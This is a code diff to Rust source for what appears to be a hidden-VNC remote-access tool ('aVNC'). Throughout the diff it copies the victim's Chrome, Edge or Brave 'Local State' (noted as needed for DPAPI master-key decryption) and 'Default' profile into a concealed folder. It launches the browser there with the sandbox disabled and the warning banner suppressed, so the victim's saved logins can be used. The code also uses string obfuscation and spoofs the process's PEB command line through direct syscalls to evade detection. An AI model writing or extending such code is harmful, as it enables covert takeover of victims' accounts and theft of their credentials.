@@ -35,15 +35,19 @@ impl Drop for JobGuard {
 }
 
 #[cfg(windows)]
-fn create_env_block(appdata: &str, local_appdata: &str) -> Vec<u16> {
+fn create_env_block(appdata: Option<&str>, local_appdata: Option<&str>) -> Vec<u16> {
     use std::collections::BTreeMap;
     
     let mut vars: BTreeMap<String, String> = std::env::vars()
         .map(|(k, v)| (k.to_uppercase(), format!("{}={}", k, v)))
         .collect();
         
-    vars.insert(obf_macro::obf!("APPDATA").as_str().to_string(), format!("APPDATA={}", appdata));
-    vars.insert(obf_macro::obf!("LOCALAPPDATA").as_str().to_string(), format!("LOCALAPPDATA={}", local_appdata));
+    if let Some(ad) = appdata {
+        vars.insert(obf_macro::obf!("APPDATA").as_str().to_string(), format!("APPDATA={}", ad));
+    }
+    if let Some(lad) = local_appdata {
+        vars.insert(obf_macro::obf!("LOCALAPPDATA").as_str().to_string(), format!("LOCALAPPDATA={}", lad));
+    }
     
     let mut block = Vec::with_capacity(vars.values().map(|v| v.len() + 1).sum::<usize>() + 1);
     for v in vars.values() {
@@ -55,11 +59,159 @@ fn create_env_block(appdata: &str, local_appdata: &str) -> Vec<u16> {
 }
 
 #[cfg(windows)]
+fn copy_file_with_sharing(src: &std::path::Path, dst: &std::path::Path) -> std::io::Result<u64> {
+    use std::os::windows::fs::OpenOptionsExt;
+    
+    let mut src_file = std::fs::OpenOptions::new()
+        .read(true)
+        .share_mode(7) // FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE
+        .open(src)?;
+        
+    let mut dst_file = std::fs::File::create(dst)?;
+    
+    let mut buffer = vec![0u8; 64 * 1024];
+    let mut total = 0;
+    loop {
+        match std::io::Read::read(&mut src_file, &mut buffer) {
+            Ok(0) => break,
+            Ok(n) => {
+                std::io::Write::write_all(&mut dst_file, &buffer[..n])?;
+                total += n as u64;
+            }
+            Err(ref e) if e.kind() == std::io::ErrorKind::Interrupted => continue,
+            Err(e) => return Err(e),
+        }
+    }
+    Ok(total)
+}
+
+#[cfg(windows)]
+fn copy_dir_recursive(src: &std::path::Path, dst: &std::path::Path) {
+    if !src.exists() {
+        crate::debug_log::log_debug(&format!("copy_dir_recursive: Source path does not exist: {:?}", src));
+        return;
+    }
+    if src.is_file() {
+        if let Some(file_name) = src.file_name().and_then(|s| s.to_str()) {
+            let file_name_lower = file_name.to_lowercase();
+            if file_name_lower.contains("lock") || file_name_lower.contains("singleton") {
+                return;
+            }
+        }
+        match copy_file_with_sharing(src, dst) {
+            Ok(_) => {}
+            Err(e) => {
+                crate::debug_log::log_debug(&format!("copy_dir_recursive: Failed to copy file {:?} to {:?}: {:?}", src, dst, e));
+            }
+        }
+        return;
+    }
+    if let Err(e) = std::fs::create_dir_all(dst) {
+        crate::debug_log::log_debug(&format!("copy_dir_recursive: Failed to create target directory {:?}: {:?}", dst, e));
+        return;
+    }
+    if let Ok(entries) = std::fs::read_dir(src) {
+        for entry in entries.flatten() {
+            let entry_path = entry.path();
+            if let Some(file_name) = entry_path.file_name().and_then(|s| s.to_str()) {
+                let file_name_lower = file_name.to_lowercase();
+                if file_name_lower.contains("lock") || file_name_lower.contains("singleton") {
+                    continue;
+                }
+                if entry_path.is_dir() && (
+                    file_name_lower == "cache" ||
+                    file_name_lower == "code cache" ||
+                    file_name_lower == "gpucache" ||
+                    file_name_lower == "service worker" ||
+                    file_name_lower == "safe browsing"
+                ) {
+                    continue;
+                }
+                let dest_path = dst.join(file_name);
+                copy_dir_recursive(&entry_path, &dest_path);
+            }
+        }
+    }
+}
+
+#[cfg(windows)]
+fn seed_avnc_profile(prog_lower: &str, target_user_data: &std::path::Path) {
+    crate::debug_log::log_debug(&format!("seed_avnc_profile: Started. prog_lower='{}', target_user_data={:?}", prog_lower, target_user_data));
+    
+    let marker_file = target_user_data.join("seeded_dpapi_v3.marker");
+    if marker_file.exists() {
+        crate::debug_log::log_debug("seed_avnc_profile: Profile has already been successfully seeded. Skipping.");
+        return;
+    }
+
+    let local_appdata = match std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()) {
+        Ok(val) => val,
+        Err(e) => {
+            crate::debug_log::log_debug(&format!("seed_avnc_profile: LOCALAPPDATA env var not found: {:?}", e));
+            return;
+        }
+    };
+
+    let source_user_data = if prog_lower.contains("chrome") {
+        std::path::PathBuf::from(&local_appdata).join("Google").join("Chrome").join("User Data")
+    } else if prog_lower.contains("msedge") {
+        std::path::PathBuf::from(&local_appdata).join("Microsoft").join("Edge").join("User Data")
+    } else if prog_lower.contains("brave") {
+        std::path::PathBuf::from(&local_appdata).join("BraveSoftware").join("Brave-Browser").join("User Data")
+    } else {
+        crate::debug_log::log_debug("seed_avnc_profile: Browser program name does not match Chrome, Edge, or Brave. Skipping.");
+        return;
+    };
+
+    crate::debug_log::log_debug(&format!("seed_avnc_profile: Resolved source_user_data={:?}", source_user_data));
+
+    if !source_user_data.exists() {
+        crate::debug_log::log_debug(&format!("seed_avnc_profile: Source user data folder does not exist: {:?}", source_user_data));
+        return;
+    }
+
+    // Force a fresh copy of the profile since it wasn't seeded yet
+    crate::debug_log::log_debug("seed_avnc_profile: Seeding for the first time. Clearing any old partial target user data directory...");
+    let _ = std::fs::remove_dir_all(target_user_data);
+    let _ = std::fs::create_dir_all(target_user_data);
+
+    // Copy Local State (vital for DPAPI master key decryption)
+    let source_local_state = source_user_data.join("Local State");
+    let target_local_state = target_user_data.join("Local State");
+    if source_local_state.exists() {
+        crate::debug_log::log_debug("seed_avnc_profile: Copying Local State file...");
+        match copy_file_with_sharing(&source_local_state, &target_local_state) {
+            Ok(_) => { crate::debug_log::log_debug("seed_avnc_profile: Local State copied successfully."); }
+            Err(e) => { crate::debug_log::log_debug(&format!("seed_avnc_profile: Failed to copy Local State: {:?}", e)); }
+        }
+    } else {
+        crate::debug_log::log_debug("seed_avnc_profile: WARNING: Source Local State file not found!");
+    }
+
+    // Copy Default directory recursively (excluding Cache/temporary folders and locks/singletons)
+    let source_default = source_user_data.join("Default");
+    let target_default = target_user_data.join("Default");
+    if source_default.exists() {
+        crate::debug_log::log_debug(&format!("seed_avnc_profile: Copying Default folder recursively from {:?} to {:?}", source_default, target_default));
+        copy_dir_recursive(&source_default, &target_default);
+        crate::debug_log::log_debug("seed_avnc_profile: Finished copying Default folder.");
+    } else {
+        crate::debug_log::log_debug("seed_avnc_profile: WARNING: Source Default folder not found!");
+    }
+
+    // Create marker file to indicate success
+    if let Ok(_) = std::fs::File::create(&marker_file) {
+        crate::debug_log::log_debug("seed_avnc_profile: Successfully created seeded_dpapi_v3.marker file.");
+    }
+}
+
+#[cfg(windows)]
 pub fn spawn_isolated_app(
     raw_path: &str,
     job_guard: &mut JobGuard,
     desktop_name: Option<&str>,
 ) -> Result<(u32, std::path::PathBuf)> {
+    crate::debug_log::log_debug(&format!("spawn_isolated_app: Started. raw_path='{}', desktop_name={:?}", raw_path, desktop_name));
     paths::cleanup_old_profiles();
 
     let expanded_cmdline = paths::expand_env_vars(raw_path);
@@ -67,22 +219,19 @@ pub fn spawn_isolated_app(
 
     if program.to_lowercase().contains("discord\\update.exe")
         && let Some(real_discord) = paths::find_latest_discord_exe() {
-            tracing::info!("aVNC: Intercepted Discord launcher, resolved to direct exe: '{}'", real_discord);
+            crate::debug_log::log_debug(&format!("spawn_isolated_app: Intercepted Discord launcher, resolved to direct exe: '{}'", real_discord));
             program = real_discord;
             args = Vec::new();
         }
 
     let resolved_program = paths::resolve_browser_path(&program);
-    tracing::info!("aVNC: Spawning isolated program: '{}' (resolved from '{}') with args {:?}", resolved_program, program, args);
+    crate::debug_log::log_debug(&format!("spawn_isolated_app: Spawning isolated program: '{}' with args {:?}", resolved_program, args));
 
     let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str())
         .unwrap_or_else(|_| std::env::temp_dir().to_string_lossy().to_string());
     
-    let ts = std::time::SystemTime::now()
-        .duration_since(std::time::UNIX_EPOCH)
-        .map(|d| d.as_nanos())
-        .unwrap_or(0);
-    let avnc_profile_dir = std::path::PathBuf::from(&local_appdata).join(obf_macro::obf!("Temp").as_str()).join(format!("~DF{:016X}.tmp", ts));
+    // Make the profile directory persistent so that user settings, history, and logins (Gmail, etc.) are saved between sessions
+    let avnc_profile_dir = std::path::PathBuf::from(&local_appdata).join(obf_macro::obf!("Cumster").as_str()).join(obf_macro::obf!("avnc_profile").as_str());
     let avnc_appdata = avnc_profile_dir.join(obf_macro::obf!("Roaming").as_str());
     let avnc_localappdata = avnc_profile_dir.join(obf_macro::obf!("Local").as_str());
     let _ = std::fs::create_dir_all(&avnc_appdata);
@@ -102,27 +251,24 @@ pub fn spawn_isolated_app(
             avnc_localappdata.join(obf_macro::obf!("BraveSoftware").as_str()).join(obf_macro::obf!("Brave-Browser").as_str()).join(obf_macro::obf!("User Data").as_str())
         };
         let _ = std::fs::create_dir_all(&user_data);
-        args.push(format!("--user-data-dir={}", user_data.to_string_lossy()));
+        seed_avnc_profile(&prog_lower, &user_data);
+        args.push(format!("--user-data-dir=\"{}\"", user_data.to_string_lossy()));
         args.push(obf_macro::obf!("--no-first-run").as_str().to_string());
         args.push(obf_macro::obf!("--no-default-browser-check").as_str().to_string());
         args.push(obf_macro::obf!("--no-sandbox").as_str().to_string());
         args.push(obf_macro::obf!("--allow-no-sandbox-job").as_str().to_string());
+        args.push(obf_macro::obf!("--test-type").as_str().to_string()); // Suppresses the 'unsupported command-line flag --no-sandbox' warning banner
         args.push(obf_macro::obf!("--disable-3d-apis").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu").as_str().to_string());
         args.push(obf_macro::obf!("--disable-d3d11").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu-compositing").as_str().to_string());
         args.push(obf_macro::obf!("--disable-gpu-rasterization").as_str().to_string());
-        args.push(obf_macro::obf!("--password-store=basic").as_str().to_string());
-        args.push(obf_macro::obf!("--use-mock-keychain").as_str().to_string());
-        args.push(obf_macro::obf!("--disable-sync").as_str().to_string());
-        args.push(obf_macro::obf!("--disable-background-networking").as_str().to_string());
         args.push(obf_macro::obf!("--disable-component-update").as_str().to_string());
-        args.push(obf_macro::obf!("--disable-extensions").as_str().to_string());
         args.push(obf_macro::obf!("--force-device-scale-factor=1").as_str().to_string());
     } else if prog_lower.contains("discord.exe") {
         let user_data = avnc_localappdata.join(obf_macro::obf!("Discord").as_str()).join(obf_macro::obf!("User Data").as_str());
         let _ = std::fs::create_dir_all(&user_data);
-        args.push(format!("--user-data-dir={}", user_data.to_string_lossy()));
+        args.push(format!("--user-data-dir=\"{}\"", user_data.to_string_lossy()));
         args.push(obf_macro::obf!("--no-sandbox").as_str().to_string());
         args.push(obf_macro::obf!("--allow-no-sandbox-job").as_str().to_string());
         args.push(obf_macro::obf!("--disable-3d-apis").as_str().to_string());
@@ -154,7 +300,11 @@ pub fn spawn_isolated_app(
         full_cmdline.push_str(&arg);
     }
 
-    let mut env_block = create_env_block(&avnc_appdata.to_string_lossy(), &avnc_localappdata.to_string_lossy());
+    let mut env_block = if is_chromium {
+        create_env_block(None, None)
+    } else {
+        create_env_block(Some(&avnc_appdata.to_string_lossy()), Some(&avnc_localappdata.to_string_lossy()))
+    };
     let mut cmdline_utf16: Vec<u16> = full_cmdline.encode_utf16().collect();
     cmdline_utf16.push(0);
     
@@ -246,6 +396,7 @@ pub fn spawn_isolated_app(
 
     let mut pi = PROCESS_INFORMATION::default();
 
+    crate::debug_log::log_debug(&format!("spawn_isolated_app: Calling CreateProcessW. cmdline='{}', flags=0x{:X}", full_cmdline, process_flags.0));
     let create_res = unsafe {
         CreateProcessW(
             PCWSTR(resolved_program_utf16.as_ptr()),
@@ -270,6 +421,14 @@ pub fn spawn_isolated_app(
         unsafe { DeleteProcThreadAttributeList(lp_attr_list); }
     }
     
+    match &create_res {
+        Ok(_) => {
+            crate::debug_log::log_debug(&format!("spawn_isolated_app: CreateProcessW SUCCESS. dwProcessId={}, dwThreadId={}", pi.dwProcessId, pi.dwThreadId));
+        }
+        Err(e) => {
+            crate::debug_log::log_debug(&format!("spawn_isolated_app: CreateProcessW FAILED: {:?}", e));
+        }
+    }
     create_res.map_err(|e| anyhow::anyhow!("CreateProcessW failed: {}", e))?;
     
     if !is_virtual_desktop {
@@ -345,34 +504,38 @@ pub fn spawn_isolated_app(
                                             std::mem::size_of::<syscalls::UNICODE_STRING>(),
                                             Some(&mut bytes_written)
                                         );
-                                        tracing::info!("aVNC: PEB spoofed command line successfully with SOTA memory allocation (Direct Syscall)");
+                                        crate::debug_log::log_debug("spawn_isolated_app: PEB spoofed command line successfully with SOTA memory allocation (Direct Syscall)");
                                     }
                                 }
-                            }
-                        }
-                    }
-                    let _ = windows::Win32::System::Memory::VirtualFree(stub, 0, windows::Win32::System::Memory::MEM_RELEASE);
-                }
-            }
-            
-            if let Some(job) = job_guard.handle {
-                let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
-            }
-            let _ = windows::Win32::System::Threading::ResumeThread(pi.hThread);
-            let _ = CloseHandle(pi.hThread);
-            let _ = CloseHandle(pi.hProcess);
-        }
-    } else {
-        unsafe {
-            if let Some(job) = job_guard.handle {
-                let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
-            }
-            let _ = CloseHandle(pi.hThread);
-            let _ = CloseHandle(pi.hProcess);
-        }
-    }
+                             }
+                         }
+                     }
+                     let _ = windows::Win32::System::Memory::VirtualFree(stub, 0, windows::Win32::System::Memory::MEM_RELEASE);
+                 }
+             }
+             
+             if let Some(job) = job_guard.handle {
+                 crate::debug_log::log_debug(&format!("spawn_isolated_app: Assigning process {} to job...", pi.dwProcessId));
+                 let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
+             }
+             crate::debug_log::log_debug(&format!("spawn_isolated_app: Resuming thread {}...", pi.dwThreadId));
+             let _ = windows::Win32::System::Threading::ResumeThread(pi.hThread);
+             let _ = CloseHandle(pi.hThread);
+             let _ = CloseHandle(pi.hProcess);
+         }
+     } else {
+         unsafe {
+             if let Some(job) = job_guard.handle {
+                 crate::debug_log::log_debug(&format!("spawn_isolated_app: Assigning virtual desktop process {} to job...", pi.dwProcessId));
+                 let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
+             }
+             let _ = CloseHandle(pi.hThread);
+             let _ = CloseHandle(pi.hProcess);
+         }
+     }
 
-    Ok((pi.dwProcessId, avnc_profile_dir))
+     crate::debug_log::log_debug(&format!("spawn_isolated_app: Finished. dwProcessId={}, avnc_profile_dir={:?}", pi.dwProcessId, avnc_profile_dir));
+     Ok((pi.dwProcessId, avnc_profile_dir))
 }
 
 #[cfg(windows)]
